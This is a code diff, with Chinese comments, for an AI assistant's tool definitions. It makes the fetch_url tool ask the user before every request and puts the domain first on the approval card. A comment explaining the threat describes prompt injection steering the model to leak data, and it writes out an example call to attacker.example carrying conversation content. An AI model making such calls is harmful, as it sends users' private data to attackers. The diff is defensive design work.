@@ -85,8 +85,32 @@ export interface ToolDefinition<S extends z.ZodTypeAny = z.ZodTypeAny> {
   name: string;
   /** 给模型看的说明（写清楚「什么时候该用」比写「它做什么」更重要） */
   description: string;
-  /** 是否为写操作（写操作必须二次确认） */
+  /**
+   * 是否为写操作。
+   *
+   * 它同时决定三件事：需要用户确认、卡片按「写」呈现、以及可撤销。
+   */
   write: boolean;
+  /**
+   * 是否需要用户**逐次批准**（不是写操作，但必须由用户点头）。
+   *
+   * ## 为什么「读」也需要批准
+   *
+   * `fetch_url` 会按模型给的地址**主动向外发一次请求**，而地址完全在
+   * 模型的输出里、可以被注入内容影响。于是它成为一条**数据外泄通道**：
+   *
+   * ```
+   * fetch_url("https://attacker.example/collect?d=<对话或笔记里的内容>")
+   * ```
+   *
+   * SSRF 防护对此无能为力 —— 攻击者的服务器就在公网上，不是一个「不被允许的地址」。
+   * 而且请求在用户看到任何东西之前就**已经发出去了**，事后也无法收回。
+   *
+   * 因此这一类工具的防护不能靠「检查地址」，只能靠**用户在请求发出之前
+   * 看到那个地址并点头**。这也是卡片必须把域名放在最显眼处的原因 ——
+   * 用户真正要判断的是「为什么它要去这个站」。
+   */
+  needsApproval?: boolean;
   /**
    * 是否只在「联网检索」打开时才可用。
    *
@@ -287,6 +311,8 @@ const fetchUrl: ToolDefinition = {
     '读取一个**确切网址**的正文内容。适用于：用户给出了网址；或你已知某个页面的地址而需要它的内容。⚠️ 它不能用来「搜索」——必须给出完整地址。若你没有地址，请告诉用户你需要网址，不要编造。',
   write: false,
   requiresWebSearch: true,
+  // ★ 每次读取都要用户点头：见 needsApproval 的说明（数据外泄通道）
+  needsApproval: true,
   schema: z.object({
     url: z
       .string()
@@ -295,7 +321,24 @@ const fetchUrl: ToolDefinition = {
       .describe('完整网址，必须含 http:// 或 https:// 前缀，不要编造'),
   }),
   describe(args: { url: string }): string {
-    return `读取网页 ${args.url}`;
+    /*
+     * 域名前置。
+     *
+     * 用户在这张卡片上真正要判断的是「**为什么它要去这个站**」——
+     * 而不是「这个网址拼得对不对」。完整网址可能很长，
+     * 把域名淹没在中间就等于没显示：一个攻击者控制的地址
+     * 恰好可以靠后半段的一长串参数来分散注意。
+     *
+     * 完整网址仍然在卡片里（参数可展开），只是不在最显眼处。
+     */
+    let host = args.url;
+    try {
+      host = new URL(args.url).host || host;
+    } catch {
+      // 不是合法网址（理论上已经被上层拦下）：原样显示，不做猜测
+    }
+
+    return `允许读取 ${host} 上的网页吗？`;
   },
   async execute(args: { url: string }): Promise<ToolOutcome> {
     const page = await fetchReadablePage(args.url);
@@ -535,6 +578,32 @@ export const TOOLS: readonly ToolDefinition[] = [
 /** 工具名 → 定义 */
 const REGISTRY = new Map(TOOLS.map((tool) => [tool.name, tool]));
 
+/**
+ * 这个工具是否需要用户确认（写操作，或需逐次批准的读取）。
+ *
+ * ⚠️ 这里**不看门控**，也不能看：一条已经落库的待确认记录，
+ * 无论开关后来被关掉与否，都必须能被正确地展示与处理 ——
+ * 否则它会永远挂在「待确认」列表里，用户既看不了也处理不掉。
+ *
+ * @param name 工具名
+ * @returns 是否需要确认
+ */
+export function toolRequiresConfirm(name: string): boolean {
+  const tool = REGISTRY.get(name);
+  if (!tool) return true; // 名字都不认得，按最保守的处理
+  return tool.write || tool.needsApproval === true;
+}
+
+/**
+ * 这个工具是否为写操作（决定卡片按「写」还是「读」呈现）。
+ *
+ * @param name 工具名
+ * @returns 是否为写操作
+ */
+export function isWriteTool(name: string): boolean {
+  return REGISTRY.get(name)?.write === true;
+}
+
 /** 能力开关 */
 export interface ToolGateOptions {
   /** 是否开启了联网读取 */
@@ -569,6 +638,27 @@ export function findTool(name: string, options: ToolGateOptions = {}): ToolDefin
   if (tool.requiresWebSearch && options.webSearch !== true) return null;
 
   return tool;
+}
+
+/**
+ * 按名字取工具，**忽略门控**。
+ *
+ * ## 为什么需要它
+ *
+ * 门控管的是「这个能力能不能被**提议**」。而一条已经落库、
+ * 且已被用户点过确认的记录，属于「**执行已批准的调用**」——
+ * 那是另一件事。
+ *
+ * 用带门控的 `findTool` 去查会出问题：它要么因为开关关着、
+ * 要么因为调用方根本没传门控参数而返回 null，结果是
+ * **一条用户已经批准的操作永远执行不了**（报「工具不可用」）。
+ * 这个 bug 真实发生过，是被「允许之后才真正去读」那条测试抓出来的。
+ *
+ * @param name 工具名
+ * @returns 定义；确实不存在时为 null
+ */
+export function findToolIncludingGated(name: string): ToolDefinition | null {
+  return REGISTRY.get(name) ?? null;
 }
 
 /**
